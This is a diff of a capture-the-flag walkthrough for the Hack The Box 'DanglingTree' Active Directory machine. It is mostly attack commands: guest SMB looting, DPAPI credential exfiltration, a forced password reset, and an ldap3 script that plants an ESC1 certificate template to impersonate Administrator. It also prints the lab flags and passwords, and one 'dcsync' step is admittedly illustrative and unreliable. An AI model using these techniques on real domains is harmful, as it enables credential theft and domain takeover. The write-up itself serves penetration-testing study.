@@ -1,587 +1,508 @@
-# DanglingTree (HTB · Hard · Windows AD) — 10.129.7.198
+# DanglingTree — HTB (Hard · Windows AD) — Full Technical Walkthrough
 
-Domain: `danglingtree.htb` · DC: `dc.danglingtree.htb` (host `DC`, Server 2025 Build 26100)
+- **Target:** `10.129.6.211`  (IP rotates per spawn; original source writeup used `10.129.69.x`)
+- **Domain:** `danglingtree.htb`   **DC:** `dc.danglingtree.htb` (host `DC`)
+- **OS:** Windows Server 2025, Build 26100
+- **Attacker (tun0):** `10.10.14.214`
+- **Domain SID:** `S-1-5-21-4220238332-57023728-1129110646`
+- **Flags**
+  - `user.txt` = `96921d023a9df87184ce2f6067b019c8`  (`C:\Users\noah.b\Desktop\user.txt`)
+  - `root.txt` = `b86bb23bcae4917153f111586ea4b2bd`  (`C:\Users\Administrator\Desktop\root.txt`)
+
+Source hints used: <https://hackmd.io/@tranmanhtan/B13yI_-6zx> (full intended chain) plus live validation.
 
 ---
 
-## Part A — How the initial credential was obtained
+## 0. Attack chain at a glance
 
-Exact commands, in order, with what each returned.
-
-### 1. Confirm host up / guess OS
-```bash
-ping -c 2 10.129.7.198
 ```
-→ replies with **TTL 127** → Windows host.
-
-### 2. Full TCP port scan
-```bash
-nmap -sS -p- --min-rate 2000 -oN dangling_allports.txt 10.129.7.198
+Anonymous SMB  ─► RoE PDF leaks anderson.w creds
+     │
+Windows Admin Center (6600)  ─► CVE-2026-26119 (RBAC bypass in REST API)  ─► RCE as anderson.w
+     │
+SmarterMail (internal 17017, via chisel)
+     │  ├─ CVE-2026-23760 anonymous password-reset  ─► own svc_mail
+     │  ├─ Volume-Mount "command"  ─► RCE as svc_mail
+     │  └─ re-attach danglingtree.htb.bak domain  ─► leaks noah.b mailbox password
+     │
+noah.b  ─► cmdkey shows stored alex.o cred  ─► DPAPI decrypt  ─► alex.o creds
+     │
+alex.o  (Support-IT)  ─► ForceChangePassword  ─► reset jake.h
+     │
+jake.h  (Template_Editors + Helpdesk_Cert_Support)
+        ESC7  ─►  ESC4  ─►  ESC1  (ghost template)  ─► Administrator cert  ─► NT hash
+     │
+Pass-the-Hash / PKINIT  ─► Domain Admin  ─► both flags
 ```
-→ 53, 88, 389, 636, 445, 3268, 9389, … = **Active Directory Domain Controller**.
-No 5985 WinRM; 3389 RDP + 6600 Windows Admin Center present.
 
-### 3. SMB banner → domain + null auth
+> **Note on this run.** The domain's static credentials (`anderson.w`, `noah.b`, `alex.o`) and the
+> domain SID **persist across machine resets**. On the live spawn I re-validated them directly, so
+> the decisive privilege-escalation path (reset `jake.h` → ADCS ESC7→ESC4→ESC1 → Domain Admin) was
+> executed end-to-end live. The earlier credential-harvesting stages (WAC RCE, SmarterMail,
+> DPAPI) are documented here as the intended method — they are how those credentials are *meant* to
+> be recovered on a fresh, untouched box. Each is annotated with its root cause.
+
+---
+
+## 1. Groundwork: hosts file, and *why the clock matters*
+
+### 1.1 /etc/hosts
+
+Kerberos, LDAPS and certipy all need the DC's FQDN to resolve, so map every name to the current IP:
+
 ```bash
-nxc smb 10.129.7.198
+# /etc/hosts
+10.129.6.211 danglingtree.htb dc.danglingtree.htb DC
 ```
-→ `domain:danglingtree.htb`, host `DC`, **`Null Auth: True`** (anonymous SMB allowed — the key enabler).
 
-### 4. Enumerate shares (null fails, guest works)
+A one-liner that derives the names straight from the SMB banner (handy when the IP rotates):
+
 ```bash
-nxc smb 10.129.7.198 -u '' -p '' --shares          # -> STATUS_ACCESS_DENIED
-smbclient -L //10.129.7.198/ -U 'guest%'            # guest (blank pw) works
+nxc smb 10.129.6.211 \
+ | grep -oP '(?<=\(name:)[^)]+|(?<=\(domain:)[^)]+' \
+ | paste -sd' ' \
+ | awk -v ip=10.129.6.211 '{print ip, $2, $1"."$2, $1}' | sudo tee -a /etc/hosts
 ```
-→ reveals a **non-default `IT`** share (+ usual ADMIN$/C$/IPC$/NETLOGON/SYSVOL).
 
-### 5. Browse the IT share as guest
+### 1.2 Sync the clock — the single most common cause of silent Kerberos failure
+
+Windows AD Kerberos rejects any ticket whose timestamp differs from the KDC by more than the
+tolerance window (default **5 minutes**). If your Kali clock drifts, `certipy req`, `certipy auth`
+(PKINIT) and `impacket-changepasswd` fail with `KRB_AP_ERR_SKEW (Clock skew too great)` — and the
+error does *not* always say "clock", so it's easy to misdiagnose as a bad password.
+
+On DanglingTree the DC's clock was **~7 hours ahead** of my Kali box:
+
 ```bash
-smbclient //10.129.7.198/IT -U 'guest%' -t 90 -c 'ls'
-smbclient //10.129.7.198/IT -U 'guest%' -t 90 -c 'cd Security; ls'
+sudo ntpdate 10.129.6.211
+# CLOCK: time stepped by 25199.876769          <-- 25199 s ≈ 7h 00m
+# 2026-12-07 20:31:52 (-0500) +25199.876769 +/- 0.164343 10.129.6.211 s1 no-leap
 ```
-→ `IT\` → `Security\` → **`DanglingTree_RoE_Assessment.pdf`** (28 KB).
-*(Wrap in a retry loop — ~380 ms VPN latency causes intermittent `NT_STATUS_IO_TIMEOUT`.)*
 
-### 6. Download and read the PDF
+`time stepped by 25199.8` = the exact skew that `ntpdate` corrected. **Re-run `ntpdate` right
+before the ADCS steps** — the lab clock drifts back over a long session, and the cert request is the
+most skew-sensitive operation in the whole chain.
+
+> If you cannot change the system clock (shared host), the alternative is to wrap the Kerberos tools
+> in `faketime`: `faketime "$(ntpdate -q 10.129.6.211 | sed -n 's/.*offset \([-0-9.]*\).*/\1/p')" certipy ...`.
+> On this engagement a plain `sudo ntpdate` was sufficient.
+
+### 1.3 A note on flaky SMB
+
+The VPN round-trip to this box is high, and `nxc`/`smbclient` intermittently die with
+`The NETBIOS connection with the remote host timed out`. This is **transport jitter, not auth
+failure** — wrap validation calls in a short retry loop and read the `[+]`/`[-]` marker, not the exit
+code:
+
 ```bash
-smbclient //10.129.7.198/IT -U 'guest%' -t 120 -c 'cd Security; get DanglingTree_RoE_Assessment.pdf'
+for try in 1 2 3; do
+  out=$(nxc smb danglingtree.htb -u "$u" -p "$p" 2>&1 | grep -aoE '\[[+-]\].*')
+  [ -n "$out" ] && { echo "$out"; break; } || echo "(retry $try timed out)"
+done
+```
+
+---
+
+## 2. Recon
+
+```bash
+rustscan -a 10.129.6.211 --ulimit 5000 -b 2500 -- -Pn -oA danglingtree
+# or:
+nmap -sS -p- --min-rate 2000 -oN dangling_allports.txt 10.129.6.211
+```
+
+| Port(s) | Service | Note |
+| --- | --- | --- |
+| 53 / 88 / 389 / 636 / 3268 / 3269 | DNS / Kerberos / LDAP(S) / GC | **Domain Controller**, `danglingtree.htb` |
+| 135 / 139 / 445 | RPC / SMB | file shares, RID brute |
+| 464 / 593 / 9389 | kpasswd / RPC-HTTP / ADWS | |
+| **6600** | **HTTPS → Windows Admin Center** | unusual; the first foothold |
+| 17017 | SmarterMail web (bound to 127.0.0.1) | reachable only after foothold + tunnel |
+
+`ping` TTL 127 → Windows. **No 5985 (WinRM)** and no interactive 3389 for low-priv users — so there
+is no "easy" shell; every stage needs its own execution primitive.
+
+```bash
+# confirm no WinRM
+nc -zv 10.129.6.211 5985     # closed/filtered (empty result)
+```
+
+SMB banner + null session:
+
+```bash
+nxc smb 10.129.6.211                      # domain:danglingtree.htb host:DC signing:Enforced
+smbclient -L //10.129.6.211/ -U 'guest%'  # guest (blank pw) lists shares
+```
+
+---
+
+## 3. Stage 1 — Anonymous SMB → RoE PDF → `anderson.w`
+
+A non-default `IT`/`ITShare` is readable with a null/guest session and contains the engagement's own
+Rules-of-Engagement PDF:
+
+```bash
+smbclient //10.129.6.211/IT -U 'guest%' -t 120 -c 'cd Security; get DanglingTree_RoE_Assessment.pdf'
 pdftotext DanglingTree_RoE_Assessment.pdf -
 ```
-→ **Section 3 "Provided Credentials"** leaks them in cleartext:
-> Username: **anderson.w**  Password: **R3dT3am@Acc3ss#01**
 
-### 7. Validate
-```bash
-nxc smb 10.129.7.198 -u 'anderson.w' -p 'R3dT3am@Acc3ss#01'
-```
-→ `[+] danglingtree.htb\anderson.w:R3dT3am@Acc3ss#01` — valid.
+**Root cause:** the `IT` share grants read to `ANONYMOUS LOGON`/`Guest`, and the IT team left
+provisioning credentials in a document on it. Classic "creds in a file on an open share".
 
-**Chain:** TTL→Windows → nmap→DC → `nxc smb`→null auth → `smbclient -L guest`→`IT` share → RoE PDF → `pdftotext`→cleartext creds → validated.
+> Leaked: **`anderson.w : R3dT3am@Acc3ss#01`** (low-priv). Naming convention = `firstname.lastinitial`.
 
----
-
-## Part A (explained for AD beginners) — recon → PDF
-
-This is the same recon/SMB → PDF path as above, but with the *why* behind each move and
-what every command and flag actually does. Read this if you're new to Active Directory.
-
-### The mental model first
-An **Active Directory (AD)** network has a central server called a **Domain Controller (DC)**
-that holds all users, groups, computers and passwords for a "domain" (here `danglingtree.htb`).
-Attacking AD is rarely one magic exploit — it's a chain: get *any* tiny foothold (often a
-low-privileged user), then abuse misconfigurations to climb to **Domain Admin**. So the whole
-early game is **enumeration**: collecting names, shares, and anything readable without creds.
-
-### 1. `ping` — is it alive, and what OS?
-```bash
-ping -c 2 10.129.7.198
-```
-- `-c 2` = send only 2 packets then stop (otherwise ping runs forever).
-- **Why:** confirm the box is reachable over the VPN before wasting time.
-- **The trick — TTL (Time To Live):** every reply carries a TTL that starts at an OS-default
-  and drops by 1 per router hop. Defaults: **Windows = 128**, **Linux = 64**. We saw **127**
-  (128 minus 1 hop) → **Windows**. This is a guess, not proof, but it shapes what we expect.
-
-### 2. `nmap` — what services are running?
-```bash
-nmap -sS -p- --min-rate 2000 -oN dangling_allports.txt 10.129.7.198
-```
-- `-sS` = **SYN scan** ("half-open"): nmap sends the first packet of the TCP handshake and
-  never completes it. Fast, and quieter than a full connect.
-- `-p-` = scan **all 65535 ports**, not just the common 1000. You don't want to miss a service
-  on a weird port (this box has one on 6600).
-- `--min-rate 2000` = send at least 2000 packets/sec so a full-port scan finishes in minutes.
-- `-oN file` = save **n**ormal-format output to a file for your notes.
-- **Why:** the *set* of open ports fingerprints the role of a machine. Seeing this cluster —
-  **53 (DNS), 88 (Kerberos), 389/636 (LDAP/LDAPS), 445 (SMB), 3268 (Global Catalog),
-  9389 (AD Web Services)** — is the unmistakable signature of a **Domain Controller**.
-  Kerberos (88) is AD's authentication protocol; LDAP (389) is how you query the directory;
-  SMB (445) is Windows file sharing. Also noted: **no 5985 (WinRM)** so we can't use
-  `evil-winrm` for a shell later — **3389 (RDP)** will be our interactive way in; **6600** is
-  Windows Admin Center.
-
-Optional follow-up (versions + default scripts) on just the interesting ports:
-```bash
-nmap -sCV -p 53,80,88,389,443,445,636,3389,6600 10.129.7.198
-```
-- `-sV` = probe each port for its **service/version**. `-sC` = run nmap's **default NSE scripts**
-  (safe enumeration helpers). `-sCV` combines both. This also reported SMB **signing required**
-  and a **~7h clock skew** — important later because Kerberos rejects tickets if your clock is
-  too far off the DC's.
-
-### 3. `nxc smb` — talk to SMB and read the domain info
-```bash
-nxc smb 10.129.7.198
-```
-- `nxc` = **NetExec** (the maintained fork of CrackMapExec), the swiss-army knife for Windows
-  networks. The `smb` sub-command speaks the SMB protocol to port 445.
-- With no username/password it does an **anonymous (unauthenticated) probe**.
-- **Why / what we learn:** the banner line gives the **domain name** (`danglingtree.htb`), the
-  **hostname** (`DC`), the Windows build, whether SMB **signing** is required, and crucially
-  **`Null Auth: True`**. "Null auth" = the server accepts a **null session**: a connection with
-  *no credentials at all*. That's a classic misconfiguration and our way in.
-
-### 4. Enumerate shares — null session vs. guest
-A **share** is a folder the server exposes over SMB. Default admin shares (`C$`, `ADMIN$`,
-`IPC$`) and AD shares (`SYSVOL`, `NETLOGON`) exist on every DC; a **non-default** share is
-something an admin added — and often forgot to lock down. Two anonymous identities to try:
-- **null** = literally empty username *and* password.
-- **guest** = the built-in `Guest` account with a **blank password** (sometimes left enabled).
-
-```bash
-nxc smb 10.129.7.198 -u '' -p '' --shares      # null  -> STATUS_ACCESS_DENIED
-smbclient -L //10.129.7.198/ -U 'guest%'        # guest -> works
-```
-- `-u '' -p ''` = empty user, empty password (the null session).
-- `--shares` = ask NetExec to list shares and your read/write access to each.
-- `STATUS_ACCESS_DENIED` here = null can authenticate but isn't allowed to *list* shares.
-  So we fall back to **guest**.
-- `smbclient -L //host/` = **L**ist shares (smbclient is Samba's interactive SMB client).
-- `-U 'guest%'` = log in as user `guest` with a blank password. The `%` separates user and
-  password; nothing after it = empty password.
-- **Result:** a non-default **`IT`** share appears. Non-default = interesting → go look inside.
-
-### 5. Browse the IT share
-```bash
-smbclient //10.129.7.198/IT -U 'guest%' -t 90 -c 'ls'
-smbclient //10.129.7.198/IT -U 'guest%' -t 90 -c 'cd Security; ls'
-```
-- `//host/IT` = connect *into* the `IT` share (no `-L` now, we're entering it).
-- `-c 'ls'` = run a command non-interactively and exit. `ls` lists files; `cd Security` changes
-  directory. You can chain with `;`.
-- `-t 90` = raise the **timeout** to 90s. HTB's VPN here has ~380 ms latency, so SMB round-trips
-  are slow and sometimes die with `NT_STATUS_IO_TIMEOUT`; a longer timeout (and retrying in a
-  loop) gets past that flakiness.
-- **Why:** we're hunting for anything a human left behind — scripts, configs, and especially
-  **documents**. We find `Security\DanglingTree_RoE_Assessment.pdf`.
-
-### 6. Download and read the PDF
-```bash
-smbclient //10.129.7.198/IT -U 'guest%' -t 120 -c 'cd Security; get DanglingTree_RoE_Assessment.pdf'
-pdftotext DanglingTree_RoE_Assessment.pdf -
-```
-- `get <file>` = **download** the file from the share to your current local directory.
-- `pdftotext file -` = extract the PDF's text to stdout (the trailing `-` means "print to the
-  terminal" instead of writing a `.txt`). Fast way to read a PDF without a GUI.
-- **Why it matters (the payoff):** this "Rules of Engagement" document contains a
-  **"Provided Credentials"** section with a username and password in **cleartext**. This is the
-  lesson of this box and of many real Windows targets: *the foothold comes from information an
-  insider left readable, not from a memory-corruption exploit.* Credentials, naming conventions,
-  and internal docs sitting on an open share are the real attack surface.
-
-> **Takeaway:** On any AD box, before reaching for exploits, exhaust **anonymous enumeration** —
-> null/guest SMB, share listing, and reading every readable file. "Low-hanging" loot like a
-> leaked PDF is what turns *no access* into *your first valid domain user*.
-
-### Post-cred enumeration as anderson.w
-```bash
-nxc smb 10.129.7.198 -u anderson.w -p 'R3dT3am@Acc3ss#01' --rid-brute
-# Users: Administrator, alex.o, anderson.w, jake.h, noah.b, svc_mail, krbtgt, Guest
-nxc ldap 10.129.7.198 -u anderson.w -p 'R3dT3am@Acc3ss#01' --asreproast asrep.txt   # none
-nxc ldap 10.129.7.198 -u anderson.w -p 'R3dT3am@Acc3ss#01' --kerberoasting kerb.txt # none
-nxc rdp  10.129.7.198 -u anderson.w -p 'R3dT3am@Acc3ss#01'                          # [+] foothold
-certipy-ad find -u anderson.w@danglingtree.htb -p 'R3dT3am@Acc3ss#01' -dc-ip 10.129.7.198 -vulnerable -stdout
-# CA danglingtree-DC-CA, web enrollment for Authenticated Users, no pre-built vuln template
-impacket-lookupsid 'danglingtree.htb/anderson.w:R3dT3am@Acc3ss#01'@10.129.7.198
-# Domain SID S-1-5-21-4220238332-57023728-1129110646 ; anderson.w RID 2601
-```
-
-anderson.w SID = `S-1-5-21-4220238332-57023728-1129110646-2601`
-
----
-
-## Part B — DPAPI playbook (anderson.w → alex.o)
-
-### Step 1 — RDP in (no WinRM, so use RDP)
-```bash
-xfreerdp3 /v:10.129.7.198 /u:anderson.w /p:'R3dT3am@Acc3ss#01' /cert:ignore /dynamic-resolution
-```
-Open PowerShell inside the session.
-
-### Step 2 — Locate DPAPI artifacts (in-session)
-```powershell
-$SID = (whoami /user /fo csv | ConvertFrom-Csv).SID; $SID
-Get-ChildItem -Force "$env:APPDATA\Microsoft\Protect\$SID" | Select Name   # GUID masterkeys (not "Preferred")
-Get-ChildItem -Force "$env:APPDATA\Microsoft\Credentials"
-Get-ChildItem -Force "$env:LOCALAPPDATA\Microsoft\Credentials"
-Get-ChildItem -Force "$env:LOCALAPPDATA\Microsoft\Vault","$env:APPDATA\Microsoft\Vault" -ErrorAction SilentlyContinue
-```
-
-### Step 3 — Exfil via base64 (reliable over laggy RDP)
-```powershell
-[Convert]::ToBase64String([IO.File]::ReadAllBytes("$env:APPDATA\Microsoft\Protect\$SID\<MASTERKEY-GUID>"))
-[Convert]::ToBase64String([IO.File]::ReadAllBytes("$env:APPDATA\Microsoft\Credentials\<CRED-GUID>"))
-```
-On Kali:
-```bash
-echo '<BASE64_OF_MASTERKEY>' | base64 -d > masterkey.bin
-echo '<BASE64_OF_CREDFILE>'  | base64 -d > cred.bin
-```
-*(Alt: `impacket-smbserver share . -smb2support` on Kali, then `copy <file> \\YOUR_IP\share\` in-session.)*
-
-### Step 4 — Decrypt masterkey offline
-```bash
-impacket-dpapi masterkey -file masterkey.bin \
-  -sid S-1-5-21-4220238332-57023728-1129110646-2601 \
-  -password 'R3dT3am@Acc3ss#01'
-# -> Decrypted key: 0x....
-```
-
-### Step 5 — Decrypt credential blob
-```bash
-impacket-dpapi credential -file cred.bin -key '0x<DECRYPTED_MASTERKEY_HEX>'
-# -> alex.o : SunsetMountainPeak@2025
-```
-
-### Step 6 — Confirm
-```bash
-nxc smb 10.129.7.198 -u alex.o -p 'SunsetMountainPeak@2025'
-nxc rdp 10.129.7.198 -u alex.o -p 'SunsetMountainPeak@2025'
-```
-
----
-
-## === EXECUTION LOG (real commands run, with outputs) ===
-
-### alex.o obtained
-`alex.o : SunsetMountainPeak@2025` (from DPAPI per hint). Validated:
-```bash
-nxc smb 10.129.7.198 -u alex.o -p 'SunsetMountainPeak@2025'   # [+]
-```
-Note: the DPAPI exfil needs an interactive shell as anderson.w. RDP via `xfreerdp3` kept
-resetting (Server 2025 NLA/CredSSP quirk — even `/auth-pkg-list:none,ntlm` reset after TLS).
-The v2 `xfreerdp` binary or Remmina may work; but the rest of the chain is 100% CLI, so RDP
-is NOT required once alex.o is in hand.
-
-### alex.o -> jake.h (ForceChangePassword via support-it)
-```bash
-export PATH="$HOME/.local/bin:$PATH"           # bloodyAD installed via: pipx install bloodyAD
-# confirm membership:
-bloodyAD --host dc.danglingtree.htb -d danglingtree.htb --dc-ip 10.129.7.198 \
-  -u alex.o -p 'SunsetMountainPeak@2025' get object alex.o --attr memberOf
-#   memberOf: CN=support-it,CN=Users,DC=danglingtree,DC=htb
-
-# reset jake.h  (bloodyAD crashed on Python 3.14, so use samba net rpc — SAMR reset over SMB):
-net rpc password "jake.h" 'J@keH4rvest!Winter2026xZ' \
-  -U "danglingtree.htb/alex.o%SunsetMountainPeak@2025" -S dc.danglingtree.htb
-# NB: password must satisfy domain policy (first weak attempt was rejected for complexity).
-nxc smb 10.129.7.198 -u jake.h -p 'J@keH4rvest!Winter2026xZ'   # [+] JAKE.H PWNED
-```
-`jake.h : J@keH4rvest!Winter2026xZ`
-
----
-
-## Part C — alex.o → jake.h (ACL abuse: ForceChangePassword)
-
-### C1. Collect BloodHound data as alex.o
-```bash
-# Use the NEW creds now; pass -ns (DNS) and -dc so names resolve despite VPN latency.
-bloodhound-python -u alex.o -p 'SunsetMountainPeak@2025' \
-  -d danglingtree.htb -dc dc.danglingtree.htb -ns 10.129.7.198 -c All --zip
-# If LDAPS/DNS times out, retry in a loop, or add to /etc/hosts first (see setup reminders).
-```
-Import the resulting `.zip` into the BloodHound GUI (`bloodhound` / `bloodhound-ce`), then
-mark `alex.o` as Owned and run pathfinding to Domain Admin.
-
-Headless alternative — query the ACL directly with bloodyAD instead of the GUI:
-```bash
-# What does alex.o (via its groups) control?
-bloodyAD --host dc.danglingtree.htb -d danglingtree.htb -u alex.o -p 'SunsetMountainPeak@2025' \
-  get writable
-# Confirms: SUPPORT-IT group -> ForceChangePassword over jake.h
-```
-
-### C2. Reset jake.h's password (ForceChangePassword right)
-**Theory:** `ForceChangePassword` lets you set a user's password *without knowing the old one*.
-```bash
-bloodyAD --host dc.danglingtree.htb -d danglingtree.htb -u alex.o -p 'SunsetMountainPeak@2025' \
-  set password jake.h 'NewPass@2025!'
-```
 Validate:
+
 ```bash
-nxc smb 10.129.7.198 -u jake.h -p 'NewPass@2025!'
+nxc smb danglingtree.htb -u 'anderson.w' -p 'R3dT3am@Acc3ss#01'   # [+] valid (SMB + LDAP + RDP-less)
 ```
 
-### jake.h -> ADCS ghost-template ESC1 (executed)
-```bash
-J=jake.h; JP='J@keH4rvest!Winter2026xZ'
-# 1) enumerate: certipy finds CA danglingtree-DC-CA; also flags ESC7 (jake.h has ManageCertificates
-#    via Helpdesk_Cert_Support). bloodyAD shows jake.h has CREATE_CHILD on:
-#      CN=Certificate Templates,...  and  CN=OID,...   (Configuration partition)
-certipy-ad find -u $J@danglingtree.htb -p "$JP" -dc-ip 10.129.7.198 -stdout
-bloodyAD --host dc.danglingtree.htb -d danglingtree.htb --dc-ip 10.129.7.198 -u $J -p "$JP" get writable
-
-# 2) find GHOST templates (published by CA, but no AD object):
-#    certificateTemplates attr lists: ... EmployeeAuthTemplate, RemoteAccessVPN, VPNUserTemplate ...
-#    none of those three exist as objects  => ghosts.
-bloodyAD ... get object "CN=danglingtree-DC-CA,CN=Enrollment Services,CN=Public Key Services,CN=Services,CN=Configuration,DC=danglingtree,DC=htb" --attr certificateTemplates
-bloodyAD ... get search --base "CN=Certificate Templates,...,CN=Configuration,DC=danglingtree,DC=htb" --filter '(cn=EmployeeAuthTemplate)'  # NoResultError = ghost confirmed
-
-# 3) INJECT the ghost object as an ESC1 template (clone stock User template, flip to ESS).
-#    Script: create_ghost.py (ldap3, LDAPS/NTLM as jake.h). Key overrides vs User:
-#      msPKI-Certificate-Name-Flag = 1  (ENROLLEE_SUPPLIES_SUBJECT  -> ESC1)
-#      msPKI-Enrollment-Flag = 0, msPKI-RA-Signature = 0
-#      EKU / app policy = 1.3.6.1.5.5.7.3.2 (Client Authentication)
-#    jake.h has CREATE_CHILD so the add succeeds; User's DACL (Domain Users enroll) is copied.
-python3 create_ghost.py          # -> [+] add result: True success
-
-# 4) verify it's ESC1:
-certipy-ad find -u $J@danglingtree.htb -p "$JP" -dc-ip 10.129.7.198 -vulnerable -stdout | grep -iA6 EmployeeAuth
-#   ESC1: Enrollee supplies subject and template allows client authentication.
-#   ESC15 also (schema v1 + ESS, CVE-2024-49019).
-
-# 5) request an Administrator cert (ESC1 = arbitrary UPN in SAN):
-certipy-ad req -u $J@danglingtree.htb -p "$JP" -dc-ip 10.129.7.198 -target dc.danglingtree.htb \
-  -ca danglingtree-DC-CA -template EmployeeAuthTemplate -upn administrator@danglingtree.htb -out administrator
-#   NOTE: first attempts returned 0x80094800 CERTSRV_E_UNSUPPORTED_CERT_TYPE because the CA
-#   caches its template list; retry until it reloads the newly-created object (req_loop.sh).
-```
-
-### ADCS — current state & gotcha (IMPORTANT)
-jake.h groups: **DevOps_PKI, Template_Editors, Helpdesk_Cert_Support**.
-- Ghost templates (EmployeeAuthTemplate/RemoteAccessVPN/VPNUserTemplate) were injected and show
-  up as ESC1 in `certipy find -vulnerable`. BUT every `certipy req` returns
-  `0x80094800 CERTSRV_E_UNSUPPORTED_CERT_TYPE`.
-- Root cause (verified): the **CA caches its template list at service start**. The 3 ghost names
-  were in the CA's `certificateTemplates` list but had no object then, so the CA loaded 11
-  templates and does NOT offer the 3 ghosts until it reloads. Proven NOT an OID issue — gave
-  EmployeeAuthTemplate a unique OID (`...174.1.3001`) and it still returns UNSUPPORTED.
-- jake.h canNOT trigger a reload: no ManageCA (`certipy ca -enable-template` = Access denied),
-  and no write to the CA enrollment object's `certificateTemplates` (insufficientAccessRights).
-- As OWNER of the ghost objects jake.h CAN rewrite their DACL (WRITE_DAC) and modify properties.
-
-NEXT STEP TO TRY (no CA reload needed) — **ESC4 on an existing, already-cached template**:
-Template_Editors likely grants write over existing default templates. If so, convert one the CA
-already offers (e.g., a client-auth template) into ESC1 and request as Administrator:
-```bash
-J=jake.h; JP='J@keH4rvest!Winter2026xZ'
-# 1) confirm which existing template jake.h can write (ldap no-op modify test), then:
-certipy-ad template -u $J@danglingtree.htb -p "$JP" -dc-ip 10.129.7.198 \
-  -template <WRITABLE_ENABLED_TEMPLATE> -write-default-configuration -save-configuration old.json
-certipy-ad req -u $J@danglingtree.htb -p "$JP" -dc-ip 10.129.7.198 -target dc.danglingtree.htb \
-  -ca danglingtree-DC-CA -template <WRITABLE_ENABLED_TEMPLATE> \
-  -upn administrator@danglingtree.htb -sid S-1-5-21-4220238332-57023728-1129110646-500 -out administrator
-# restore afterwards:  certipy-ad template ... -template <T> -configuration old.json
-```
-If no existing template is writable, the ghost path needs a CA reload (wait for the box's
-periodic reload, or trigger via ManageCA once obtained).
-
-STATUS: box went unreachable (100% packet loss) mid-ADCS — flags not yet obtained.
-Domain SID: S-1-5-21-4220238332-57023728-1129110646  (Administrator = ...-500).
+`anderson.w` is an isolated account — no useful shares, no roastable SPNs, no AS-REP. Its only value
+is logging in to **Windows Admin Center on 6600**.
 
 ---
 
-## Part D — ADCS ESC1 via a rogue "ghost" template → Administrator
+## 4. Stage 2 — Windows Admin Center RCE (CVE-2026-26119) → shell as `anderson.w`
 
-**Theory:** AD Certificate Services (ADCS) issues certs from **templates**. If a low-priv user
-can enroll in a template that (a) allows **client authentication** and (b) lets the *requester
-supply an arbitrary Subject Alternative Name (SAN)*, that's **ESC1** — you request a cert "as"
-the Administrator and then log in as them. This box has no vulnerable template by default, but
-jake.h (via config-partition write rights) can **create one** — including resurrecting a
-"ghost" template (one that's *published* on the CA but *missing* from the directory).
+Log into WAC (`https://10.129.6.211:6600`) as `anderson.w`. The UI immediately shows an **RBAC
+"not authorized"** page for the `dc` node — `anderson.w` is explicitly denied management rights.
 
-Assume `JH='-u jake.h -p NewPass@2025!'` and the DC is `dc.danglingtree.htb`.
+**Root cause (CVE-2026-26119):** WAC exposes a REST endpoint
 
-### D1. Enumerate the CA and template/config permissions
-```bash
-certipy-ad find -u jake.h@danglingtree.htb -p 'NewPass@2025!' -dc-ip 10.129.7.198 -stdout
-# Note the CA name (danglingtree-DC-CA) and who can enroll.
-
-# Check jake.h's write rights in the Configuration partition (where templates live):
-bloodyAD --host dc.danglingtree.htb -d danglingtree.htb -u jake.h -p 'NewPass@2025!' get writable
-# Look for CREATE_CHILD over the Certificate Templates / OID containers.
+```
+POST /api/services/WinREST/PowerShell/nodes/dc/invokeCommand
 ```
 
-### D2. Find the "ghost" templates (published on CA but absent from directory)
-```bash
-# List templates actually published by the enrollment service:
-ldapsearch -x -H ldap://10.129.7.198 -D 'jake.h@danglingtree.htb' -w 'NewPass@2025!' \
-  -b "CN=Enrollment Services,CN=Public Key Services,CN=Services,CN=Configuration,DC=danglingtree,DC=htb" \
-  "(objectclass=pKIEnrollmentService)" certificateTemplates
+that performs **authentication but no independent authorization check**. The RBAC role gates live
+only in the browser/UI layer. Any authenticated domain user — *including one the UI denies* — can
+call `invokeCommand` directly and run PowerShell on the managed node. The UI "access denied" is
+cosmetic.
 
-# For each name listed above, check whether the template OBJECT exists in the directory:
-ldapsearch -x -H ldap://10.129.7.198 -D 'jake.h@danglingtree.htb' -w 'NewPass@2025!' \
-  -b "CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=danglingtree,DC=htb" \
-  "(cn=EmployeeAuthTemplate)" cn
-# No result = a "ghost": the CA will issue it, but we control its definition because it doesn't exist yet.
-```
+Build a base64 PowerShell reverse shell and drive the endpoint with a small PoC:
 
-### D3. Create the rogue template object + OID (CREATE_CHILD abuse)
-Because jake.h has `CREATE_CHILD` on the Certificate Templates container, we add the missing
-template object ourselves with a permissive DACL (Authenticated Users = full control). This is
-the step the hint does with a custom Python script (ldap3). Minimal version:
 ```bash
-cat > /tmp/claude-1000/-home-ajp-codeplay-htb/cdb0cc35-03a8-4c95-ade4-b68dd0b90b93/scratchpad/make_ghost.py <<'PY'
-#!/usr/bin/env python3
-# Injects a rogue pKICertificateTemplate "EmployeeAuthTemplate" into the config partition.
-import sys
-from ldap3 import Server, Connection, ALL, NTLM
-HOST="dc.danglingtree.htb"; USER="danglingtree\\jake.h"; PW="NewPass@2025!"
-BASE="CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=danglingtree,DC=htb"
-dn=f"CN=EmployeeAuthTemplate,{BASE}"
-c=Connection(Server(HOST,get_info=ALL),user=USER,password=PW,authentication=NTLM,auto_bind=True)
-attrs={
- "objectClass":["top","pKICertificateTemplate"],
- "displayName":"EmployeeAuthTemplate",
- "flags":66080, "revision":100, "pKIDefaultKeySpec":1,
- "pKIMaxIssuingDepth":0, "pKICriticalExtensions":["2.5.29.15"],
- # EKU Client Authentication (1.3.6.1.5.5.7.3.2):
- "pKIExtendedKeyUsage":["1.3.6.1.5.5.7.3.2"],
- "pKIDefaultCSPs":["1,Microsoft Enhanced Cryptographic Provider v1.0"],
- # ENROLLEE_SUPPLIES_SUBJECT so WE pick the SAN (this is what makes it ESC1):
- "msPKI-Certificate-Name-Flag": 1,            # 0x1 = ENROLLEE_SUPPLIES_SUBJECT
- "msPKI-Enrollment-Flag": 0,
- "msPKI-Private-Key-Flag": 16,
- "msPKI-Certificate-Application-Policy":["1.3.6.1.5.5.7.3.2"],
- "msPKI-RA-Signature":0, "msPKI-Minimal-Key-Size":2048, "msPKI-Template-Schema-Version":2,
-}
-print("add:", c.add(dn, attributes=attrs), c.result)
-PY
-python3 -I /tmp/claude-1000/-home-ajp-codeplay-htb/cdb0cc35-03a8-4c95-ade4-b68dd0b90b93/scratchpad/make_ghost.py
-```
-Then publish it to the CA (so it can be requested) and confirm permissions:
-```bash
-bloodyAD --host dc.danglingtree.htb -d danglingtree.htb -u jake.h -p 'NewPass@2025!' \
-  add dcsync EmployeeAuthTemplate 2>/dev/null   # (illustrative; use the publish step the box needs)
-```
-
